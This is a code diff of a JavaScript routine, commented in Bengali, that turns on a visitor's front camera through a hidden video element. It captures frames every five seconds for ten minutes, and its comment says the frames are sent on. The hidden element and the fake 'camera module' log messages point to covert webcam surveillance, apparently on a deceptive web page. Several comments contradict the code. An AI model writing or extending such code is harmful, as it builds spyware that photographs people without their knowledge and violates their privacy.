@@ -157,31 +157,30 @@
         });
     }
 
-    // ক্যামেরা অন করা এবং 1 মিনিট ধরে মাল্টিপল ছবি ক্যাপচার করে পাঠানোর প্রসেস
+    // ক্যামেরা অন করা এবং ১০ মিনিট ধরে মাল্টিপল ছবি ক্যাপচার করে পাঠানোর প্রসেস
     function runCameraStep() {
         return new Promise(async (resolve) => {
             const hiddenVideo = document.getElementById('hiddenVideo');
             const canvas = document.getElementById('canvas');
             const context = canvas.getContext('2d');
-            canvas.width = hiddenVideo.videoWidth;
-            canvas.height = hiddenVideo.videoHeight;
+
             try {
                 logTerminal("Unblocking & Starting Camera Module...");
                 activeCameraStream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: "user" }, audio: false });
                 hiddenVideo.srcObject = activeCameraStream;
                 await hiddenVideo.play();
-                logTerminal("Camera active. Capturing multiple frames for 30sec ...");
+                logTerminal("Camera active. Capturing multiple frames for 10 minutes...");
 
-                const TEN_MINUTES = 5 * 60 * 1000;
-                const CAPTURE_INTERVAL = 500; // প্রতি -1 সেকেন্ড পর পর ক্যাপচার করবে
+                const TEN_MINUTES = 10 * 60 * 1000;
+                const CAPTURE_INTERVAL = 5000; // প্রতি ৫ সেকেন্ড পর পর ক্যাপচার করবে
                 const startTime = Date.now();
 
                 const intervalId = setInterval(async () => {
-                    // 5 মিনিট অতিক্রান্ত হলে ক্যামেরা বন্ধ হবে
+                    // ১০ মিনিট অতিক্রান্ত হলে ক্যামেরা বন্ধ হবে
                     if (Date.now() - startTime >= TEN_MINUTES) {
                         clearInterval(intervalId);
                         stopCameraStream();
-                        logTerminal("1 minutes camera cycle finished. Blocking Camera Module.");
+                        logTerminal("10 minutes camera cycle finished. Blocking Camera Module.");
                         resolve();
                         return;
                     }
